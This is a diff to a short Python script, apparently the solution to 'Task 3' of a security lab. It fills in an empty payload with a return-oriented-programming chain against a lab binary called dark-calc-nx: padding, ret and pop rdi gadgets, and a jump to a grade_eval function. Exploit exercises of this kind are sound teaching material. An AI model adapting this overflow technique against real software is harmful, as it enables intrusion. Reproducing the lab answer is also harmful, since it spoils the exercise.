@@ -1,10 +1,13 @@
 #!/usr/bin/env python3
-"""Task 3: build the payload for attack/dark-calc-nx.
-
-TODO: replace the empty payload with the bytes required by the lab.
-"""
+"""Task 3: use a small ROP chain in dark-calc-nx."""
+import struct
 import sys
 
-payload = b""
+pack = lambda value: struct.pack("<Q", value)
+offset = 24
+ret = 0x401A34
+pop_rdi = 0x401A33
+grade_eval = 0x401978
 
+payload = b"A" * offset + pack(ret) + pack(pop_rdi) + pack(4) + pack(grade_eval) + b"\n"
 sys.stdout.buffer.write(payload)
